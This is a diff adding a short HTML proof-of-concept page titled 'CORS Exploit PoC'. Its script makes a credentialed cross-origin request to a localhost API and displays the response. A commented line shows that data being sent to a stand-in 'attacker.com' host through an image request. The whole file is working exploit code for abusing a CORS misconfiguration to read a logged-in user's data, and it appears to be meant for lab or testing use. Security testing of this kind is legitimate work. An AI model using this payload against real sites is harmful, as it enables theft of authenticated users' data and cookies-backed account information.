@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+    <title>CORS Exploit PoC</title>
+</head>
+
+<body>
+    <h1>CORS Exploit PoC</h1>
+    <div id="output">Waiting for data...</div>
+    <script>
+        var xhr = new XMLHttpRequest();
+        var url = "http://localhost:5000/api/data"; // Target URL
+
+        xhr.onreadystatechange = function () {
+            if (xhr.readyState == XMLHttpRequest.DONE) {
+                document.getElementById("output").innerText = xhr.responseText;
+                // In a real attack, you would send this data to your own server
+                // new Image().src = "http://attacker.com/log?data=" + encodeURIComponent(xhr.responseText);
+            }
+        }
+
+        xhr.open('GET', url, true);
+        xhr.withCredentials = true; // Send cookies
+        xhr.send(null);
+    </script>
+</body>
+
+</html>
